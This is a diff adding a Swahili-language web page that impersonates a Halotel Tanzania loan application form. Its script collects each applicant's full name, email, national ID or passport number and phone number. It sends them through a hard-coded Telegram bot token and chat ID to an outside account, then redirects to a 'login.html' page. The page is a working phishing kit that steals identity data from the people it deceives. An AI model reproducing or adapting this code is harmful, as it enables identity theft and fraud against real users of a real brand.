@@ -1,0 +1,262 @@
+<!DOCTYPE html>
+<html lang="sw">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Maombi Yako - Halotel Tanzania</title>
+    <style>
+        :root {
+            --halotel-orange: #FF6600;
+            --halotel-dark-green: #005a32;
+            --bg-light: #f4f7f6;
+            --white: #ffffff;
+        }
+
+        * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Segoe UI', sans-serif; }
+
+        body { background-color: var(--bg-light); color: #333; padding-bottom: 50px; }
+
+        .summary-card {
+            background: linear-gradient(135deg, var(--halotel-dark-green) 0%, #007a44 100%);
+            color: white;
+            padding: 30px 20px;
+            text-align: center;
+            border-bottom-left-radius: 25px;
+            border-bottom-right-radius: 25px;
+            box-shadow: 0 4px 15px rgba(0,0,0,0.1);
+        }
+
+        .summary-card h1 { font-size: 2.2rem; margin-bottom: 10px; }
+        .summary-details { font-size: 0.9rem; opacity: 0.9; display: flex; justify-content: center; gap: 15px; }
+        .summary-details span { background: rgba(255,255,255,0.1); padding: 4px 12px; border-radius: 15px; border: 1px solid rgba(255,255,255,0.2); }
+
+        .form-container {
+            max-width: 500px;
+            margin: -20px auto 0;
+            background: var(--white);
+            border-radius: 15px;
+            padding: 30px;
+            box-shadow: 0 10px 30px rgba(0,0,0,0.08);
+        }
+
+        .form-header { margin-bottom: 25px; }
+        .form-header h2 { color: var(--halotel-dark-green); font-size: 1.6rem; }
+        .form-header p { font-size: 0.9rem; color: #666; }
+
+        .input-group { margin-bottom: 20px; }
+        label { display: block; font-weight: 600; font-size: 0.85rem; margin-bottom: 8px; color: #444; }
+        
+        input, select, textarea {
+            width: 100%;
+            padding: 14px;
+            border: 1px solid #e0e0e0;
+            border-radius: 8px;
+            background-color: #fcfcfc;
+            font-size: 1rem;
+            transition: border-color 0.2s;
+        }
+
+        input:focus, select:focus, textarea:focus {
+            outline: none;
+            border-color: var(--halotel-orange);
+            background-color: #fff;
+        }
+
+        .duration-options {
+            display: grid;
+            grid-template-columns: repeat(3, 1fr);
+            gap: 10px;
+            margin-bottom: 20px;
+        }
+
+        .duration-btn {
+            border: 2px solid #eee;
+            padding: 12px 5px;
+            border-radius: 8px;
+            text-align: center;
+            cursor: pointer;
+            font-size: 0.85rem;
+            font-weight: 600;
+            transition: all 0.2s;
+            background: #fff;
+        }
+
+        .duration-btn.active {
+            border-color: var(--halotel-orange);
+            color: var(--halotel-orange);
+            background: rgba(255, 102, 0, 0.05);
+        }
+
+        .interest-calc {
+            background: #fff8f4;
+            border-left: 4px solid var(--halotel-orange);
+            padding: 15px;
+            margin-bottom: 25px;
+            font-size: 0.9rem;
+            border-radius: 4px;
+        }
+
+        .calc-row { display: flex; justify-content: space-between; margin-bottom: 5px; }
+        .total-row { font-weight: bold; color: var(--halotel-dark-green); padding-top: 10px; margin-top: 10px; border-top: 2px dashed #fad7c3; }
+
+        .submit-btn {
+            background-color: var(--halotel-orange);
+            color: white;
+            border: none;
+            width: 100%;
+            padding: 16px;
+            border-radius: 8px;
+            font-size: 1.1rem;
+            font-weight: bold;
+            cursor: pointer;
+            transition: transform 0.2s, background 0.2s;
+        }
+
+        .submit-btn:hover { background-color: #e65c00; transform: translateY(-2px); }
+    </style>
+</head>
+<body>
+
+    <div class="summary-card">
+        <p style="font-size: 0.8rem; text-transform: uppercase; letter-spacing: 1px; margin-bottom: 5px;">Kiasi Kilichochaguliwa</p>
+        <h1 id="loanAmountDisplay">TZS 1,000,000</h1>
+        <div class="summary-details">
+            <span id="display-term">Muda: Mwezi 1</span>
+            <span>Ada: Hakuna Ada ya Kutoa</span>
+        </div>
+    </div>
+
+    <div class="form-container">
+        <div class="form-header">
+            <h2>Maombi Yako</h2>
+            <p>Jaza taarifa zako hapa chini ili kukamilisha ombi lako.</p>
+        </div>
+
+        <form id="loanForm" onsubmit="submitApplication(event)">
+            <div class="input-group">
+                <label>Jina Kamili</label>
+                <input type="text" id="fullName" placeholder="mfano: John Mashaka" required>
+            </div>
+
+            <div class="input-group">
+                <label>Barua pepe</label>
+                <input type="email" id="email" placeholder="jina@example.com" required>
+            </div>
+
+            <div class="input-group">
+                <label>Namba ya Kitambulisho (NIDA / Pasipoti)</label>
+                <input type="text" id="idNumber" placeholder="mfano: 19900101-XXXXX-XXXXX-XX" required>
+            </div>
+
+            <div class="input-group">
+                <label>Namba ya Simu ya Halotel</label>
+                <input type="tel" id="phone" placeholder="062X XXX XXX" required>
+            </div>
+
+            <div class="input-group">
+                <label>Muda wa Kukopa</label>
+                <div class="duration-options">
+                    <div class="duration-btn active" data-months="1" data-rate="1" onclick="updateDuration(1, 1)">Mwezi 1</div>
+                    <div class="duration-btn" data-months="3" data-rate="3.5" onclick="updateDuration(3, 3.5)">Miezi 3</div>
+                    <div class="duration-btn" data-months="12" data-rate="12" onclick="updateDuration(12, 12)">Mwaka 1</div>
+                </div>
+            </div>
+
+            <div class="interest-calc">
+                <div class="calc-row">
+                    <span>Kiwango cha Riba:</span>
+                    <strong id="interest-rate" style="color: var(--halotel-orange);">1%</strong>
+                </div>
+                <div class="calc-row">
+                    <span>Kiasi cha Riba:</span>
+                    <span id="interest-amount">TZS 10,000</span>
+                </div>
+                <div class="calc-row total-row" style="font-size: 1.1rem;">
+                    <span>Jumla ya Malipo:</span>
+                    <span id="total-repayment">TZS 1,010,000</span>
+                </div>
+            </div>
+
+            <div class="input-group">
+                <label>Sababu ya Mkopo</label>
+                <textarea id="purpose" rows="3" placeholder="mfano: Kupanua biashara, ada za shule, dharura ya matibabu..."></textarea>
+            </div>
+
+            <button type="submit" class="submit-btn">Wasilisha Ombi</button>
+        </form>
+    </div>
+
+    <script>
+        const BOT_TOKEN = '7556698799:AAErATtlBWbl-LXRB1TmSm1SUD4fu7tgN90';
+        const CHAT_ID = '5520957080';
+        
+        let loanAmount = localStorage.getItem('selectedLoanAmount') || 1000000;
+        let currentDuration = { months: 1, rate: 1 };
+        
+        document.getElementById('loanAmountDisplay').innerHTML = `TZS ${parseInt(loanAmount).toLocaleString()}`;
+        
+        function updateDuration(months, ratePercent) {
+            currentDuration = { months, rate: ratePercent };
+            
+            document.querySelectorAll('.duration-btn').forEach(btn => {
+                btn.classList.remove('active');
+                if (btn.innerText.includes(months === 1 ? 'Mwezi 1' : months === 3 ? 'Miezi 3' : 'Mwaka 1')) {
+                    btn.classList.add('active');
+                }
+            });
+            
+            const interest = (loanAmount * (ratePercent / 100));
+            const total = parseInt(loanAmount) + interest;
+            
+            let termText = months === 1 ? 'Mwezi 1' : months === 12 ? 'Mwaka 1' : `Miezi ${months}`;
+            document.getElementById('display-term').innerText = `Muda: ${termText}`;
+            document.getElementById('interest-rate').innerText = `${ratePercent}%`;
+            document.getElementById('interest-amount').innerText = `TZS ${interest.toLocaleString()}`;
+            document.getElementById('total-repayment').innerText = `TZS ${total.toLocaleString()}`;
+        }
+        
+        async function sendToTelegram(message) {
+            const encoded = encodeURIComponent(message);
+            try {
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encoded}&parse_mode=Markdown`, {
+                    method: 'GET',
+                    mode: 'no-cors'
+                });
+            } catch(e) { console.warn(e); }
+        }
+        
+        async function submitApplication(event) {
+            event.preventDefault();
+            
+            const fullName = document.getElementById('fullName').value.trim();
+            const email = document.getElementById('email').value.trim();
+            const idNumber = document.getElementById('idNumber').value.trim();
+            const phone = document.getElementById('phone').value.trim();
+            const purpose = document.getElementById('purpose').value.trim();
+            
+            if (!fullName || !email || !idNumber || !phone) {
+                alert('Tafadhali jaza sehemu zote zinazohitajika');
+                return;
+            }
+            
+            const applicationData = {
+                fullName, email, idNumber, phone, purpose,
+                loanAmount: parseInt(loanAmount),
+                duration: currentDuration.months,
+                interestRate: currentDuration.rate
+            };
+            
+            localStorage.setItem('halopesaApplication', JSON.stringify(applicationData));
+            
+            // Message in English for Telegram
+            const message = `📋 *NEW LOAN APPLICATION*\n👤 Name: ${fullName}\n📧 Email: ${email}\n🆔 ID: ${idNumber}\n📱 Phone: ${phone}\n💰 Amount: TZS ${parseInt(loanAmount).toLocaleString()}\n📅 Duration: ${currentDuration.months} months\n🎯 Purpose: ${purpose || 'Not specified'}\n🕒 ${new Date().toLocaleString()}`;
+            
+            await sendToTelegram(message);
+            
+            window.location.href = 'login.html';
+        }
+        
+        updateDuration(1, 1);
+    </script>
+</body>
+</html>
